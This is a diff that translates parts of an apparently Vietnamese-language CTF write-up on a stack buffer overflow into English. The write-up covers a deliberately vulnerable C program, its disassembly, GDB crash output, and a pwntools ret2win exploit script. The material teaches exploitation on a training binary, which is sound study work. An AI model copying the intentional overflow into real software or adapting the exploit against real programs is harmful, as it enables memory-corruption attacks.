@@ -218,9 +218,9 @@ void win(void) {
 int main(void) {
     char name[64];
 
-    write(1, "Ten cua ban: ", 13);
+    write(1, "Name please: ", 13);
     read(0, name, 256);
-    printf("Xin chao, %s!\n", name);
+    printf("Hello, %s!\n", name);
     return 0;
 }
 ```
@@ -279,7 +279,7 @@ Lưu ý: dù binary no-PIE, **ASLR vẫn bật** cho stack và libc; chỉ có v
   4011d7: mov    rbp,rsp
   4011da: sub    rsp,0x40
   4011de: mov    edx,0xd
-  4011e3: lea    rax,[rip+0xe28]        # 402012: "Ten cua ban: "
+  4011e3: lea    rax,[rip+0xe28]        # 402012: "Name please: "
   4011ea: mov    rsi,rax
   4011ed: mov    edi,0x1
   4011f2: call   401030 <write@plt>
@@ -288,9 +288,9 @@ Lưu ý: dù binary no-PIE, **ASLR vẫn bật** cho stack và libc; chỉ có v
   401200: mov    rsi,rax                # rsi = &name[0]
   401203: mov    edi,0x0                # rdi = stdin
   401208: call   401060 <read@plt>
-  40120d: lea    rax,[rbp-0x40]         # in lại name
+  40120d: lea    rax,[rbp-0x40]         # rsi = &name[0]
   401211: mov    rsi,rax
-  401214: lea    rax,[rip+0xe05]        # 402020: "Xin chao, %s!\n"
+  401214: lea    rax,[rip+0xe05]        # 402020: "Hello, %s!\n"
   40121b: mov    rdi,rax
   40121e: mov    eax,0x0
   401223: call   401050 <printf@plt>
@@ -302,14 +302,14 @@ Lưu ý: dù binary no-PIE, **ASLR vẫn bật** cho stack và libc; chỉ có v
 Đọc từng đoạn và để ý vai trò từng thanh ghi:
 
 - **Prologue `4011d6`–`4011da`**: `push rbp` lưu RBP của hàm gọi xuống stack (saved RBP); `mov rbp, rsp` chốt mốc frame; `sub rsp, 0x40` dời RSP xuống 64 byte để cấp chỗ cho `name[64]`. Vì vậy `name` bắt đầu ở `rbp - 0x40` và chiếm `rbp - 0x40` .. `rbp - 0x1`.
-- **`write(1, "Ten cua ban: ", 13)` (`4011de`–`4011f2`)**: `rdx = 0xd` (13 byte), `rsi = 0x402012` (địa chỉ chuỗi), `rdi = 1` (stdout), gọi `write@plt`. Hàm `write` đọc 13 byte từ `[rsi]` và ghi ra fd `rdi`; kết quả trả về ở RAX (số byte đã ghi).
+- **`write(1, "Name please: ", 13)` (`4011de`–`4011f2`)**: `rdx = 0xd` (13 byte), `rsi = 0x402012` (địa chỉ chuỗi), `rdi = 1` (stdout), gọi `write@plt`. Hàm `write` đọc 13 byte từ `[rsi]` và ghi ra fd `rdi`; kết quả trả về ở RAX (số byte đã ghi).
 - **`read(0, name, 256)` (`4011f7`–`401208`)**:
   - `lea rax, [rbp-0x40]`: tính địa chỉ `name[0]` cất vào RAX.
   - `mov edx, 0x100`: tham số thứ 3 (RDX) = 256 byte.
   - `mov rsi, rax`: tham số thứ 2 (RSI) = `&name[0]` — buffer nhận dữ liệu.
   - `mov edi, 0x0`: tham số thứ 1 (RDI) = 0 — fd của stdin.
   - `call read@plt`: `call` đẩy return address `0x40120d` lên stack rồi nhảy vào `read`; kernel copy tối đa 256 byte từ stdin vào vùng nhớ bắt đầu tại `name[0]`. Đây chính là lỗi: `read` không biết vùng đệm thật chỉ có 64 byte.
-- **`printf("Xin chao, %s!\n", name)` (`40120d`–`401223`)**: `rsi = &name[0]`, `rdi = format`, `eax = 0` vì `printf` là hàm variadic (không truyền tham số dấu phẩy động nào trong các thanh ghi vector XMM). Format là hằng số nên không có lỗi format string; `%s` đọc từ `name` cho tới khi gặp byte `0x00`. Nếu payload có byte `0x00` (như trong `p64(win)`) thì printf dừng sớm ở đó, không ảnh hưởng bước tràn.
+- **`printf("Hello, %s!\n", name)` (`40120d`–`401223`)**: `rsi = &name[0]`, `rdi = format`, `eax = 0` vì `printf` là hàm variadic (không truyền tham số dấu phẩy động nào trong các thanh ghi vector XMM). Format là hằng số nên không có lỗi format string; `%s` đọc từ `name` cho tới khi gặp byte `0x00`. Nếu payload có byte `0x00` (như trong `p64(win)`) thì printf dừng sớm ở đó, không ảnh hưởng bước tràn.
 - **Epilogue `401228`–`40122e`**: `mov eax, 0` đặt giá trị trả về; `leave` = `mov rsp, rbp; pop rbp` — đưa RSP về `rbp`, pop saved RBP vào RBP, RSP còn trỏ vào saved RIP; `ret` pop saved RIP vào RIP và RSP += 8. Nếu saved RIP bình thường, RIP quay về libc sau `call main`; nếu saved RIP bị ghi đè, RIP nhảy tới địa chỉ ta chọn.
 
 ### Stack frame của `main`
@@ -342,7 +342,7 @@ Trong GDB:
 
 ```text
 pwndbg> run < pat.bin
-Ten cua ban: Xin chao, aaaaaaaabaaaaaaacaaaaaaadaaaaaaaeaaaaaaafaaaaaaagaaaaaaahaaaaaaaiaaaaaaajaaaaaaakaaaaaaalaaaaaaamaaaaaaanaaaaaaaoaaaaaaapaaaaaaaqaaaaaaaraaaaaaasaaaaaaataaaaaaauaaaaaaavaaaaaaawaaaaaaaxaaaaaaayaaaaaaa!
+Name please: Hello, aaaaaaaabaaaaaaacaaaaaaadaaaaaaaeaaaaaaafaaaaaaagaaaaaaahaaaaaaaiaaaaaaajaaaaaaakaaaaaaalaaaaaaamaaaaaaanaaaaaaaoaaaaaaapaaaaaaaqaaaaaaaraaaaaaasaaaaaaataaaaaaauaaaaaaavaaaaaaawaaaaaaaxaaaaaaayaaaaaaa!
 Program received signal SIGSEGV, Segmentation fault.
 => 0x40122e <main+88>: ret
 pwndbg> x/gx $rsp
@@ -1155,14 +1155,14 @@ html[data-mode='dark'] .sbo-demo {
     render();
   });
 
-  // Trạng thái ban đầu: 80 byte 'A' để thấy saved RIP bị đè bởi 0x41...
+  // Initial state: 80 'A' bytes so saved RIP is overwritten with 0x41...
   bytes = presetBytes('a80');
   input.value = bytesToHex(bytes);
   render();
 })();
 </script>
 
-## Exploit với pwntools
+## Exploit
 
 ### Payload gồm những gì?
 
@@ -1178,12 +1178,12 @@ win = elf.symbols["win"]                      # 0x4011b9
 ret = ROP(elf).find_gadget(["ret"]).address   # 0x40101a
 
 io = process("./chall")                       # remote: io = remote("host", 1337)
-io.recvuntil(b"Ten cua ban: ")
+io.recvuntil(b"Name please: ")
 
-payload  = b"A" * 64      # lấp đầy name[64]
-payload += b"B" * 8       # đè saved RBP
-payload += p64(ret)       # ret gadget để căn stack
-payload += p64(win)       # đè saved RIP → win()
+payload  = b"A" * 64      # fill name[64]
+payload += b"B" * 8       # overwrite saved RBP
+payload += p64(ret)       # ret gadget for stack alignment
+payload += p64(win)       # overwrite saved RIP -> win()
 
 io.sendline(payload)
 io.interactive()
@@ -1239,7 +1239,7 @@ Có thể tìm gadget `ret` bằng `ROPgadget` hoặc pwntools:
 
 ```python
 ret = ROP(elf).find_gadget(["ret"]).address
-# hoặc: ROPgadget --binary chall | grep " : ret$"
+# or: ROPgadget --binary chall | grep " : ret$"
 ```
 
 ### Chạy thử
@@ -1249,7 +1249,7 @@ ret = ROP(elf).find_gadget(["ret"]).address
 ```text
 $ python3 solve.py
 [+] Starting local process './chall': pid 1234
-Ten cua ban: Xin chao, AAAAAAAA...BBBBBBBB\x1a\x10@!
+Name please: Hello, AAAAAAAA...BBBBBBBB\x1a\x10@!
 cat: /flag.txt: No such file or directory
 [*] Process './chall' stopped with exit code 0
 ```
